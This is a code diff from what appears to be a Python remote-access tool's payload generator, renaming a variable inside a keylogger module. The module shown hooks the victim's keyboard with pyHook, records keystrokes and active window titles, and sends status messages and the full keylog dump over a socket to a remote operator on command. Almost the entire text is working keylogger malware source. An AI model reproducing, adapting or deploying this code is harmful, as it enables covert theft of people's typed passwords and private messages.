@@ -12,7 +12,7 @@ def main(option):
         config.import_statements.append('from ctypes import windll')
         config.global_vars.append('keylog = ""')
         config.global_vars.append('window = ""')
-        config.global_vars.append('active = False')
+        config.global_vars.append('active_logger = False')
         config.functions.append('''
 def OnKeyboardEvent(event):
     global window
@@ -32,29 +32,29 @@ def OnKeyboardEvent(event):
     return True
 
 def key(option):
-    global active
+    global active_logger
     global keylog
     if option == 'key_start':
-        if active:
+        if active_logger:
             s.sendall('[-]Keylogger already started')
         else:
             hooks_manager = pyHook.HookManager()
             hooks_manager.KeyDown = OnKeyboardEvent
             hooks_manager.HookKeyboard()
-            active = not active
+            active_logger = not active_logger
             s.sendall('[+]Activated keylogger')
             while True:
-                if not active:
+                if not active_logger:
                     hooks_manager.UnhookKeyboard()
                     windll.user32.PostQuitMessage(0)
                     return
                 else:
                     pythoncom.PumpWaitingMessages()
     elif option == 'key_stop':
-        if not active:
+        if not active_logger:
             s.sendall('[-]Keylogger not started')
         else:
-            active = not active
+            active_logger = not active_logger
             s.sendall('[+]Stopped keylogger')
     elif option == 'key_dump':
         s.sendall('[+]Keylog dump : \\n' + keylog + '\\n')
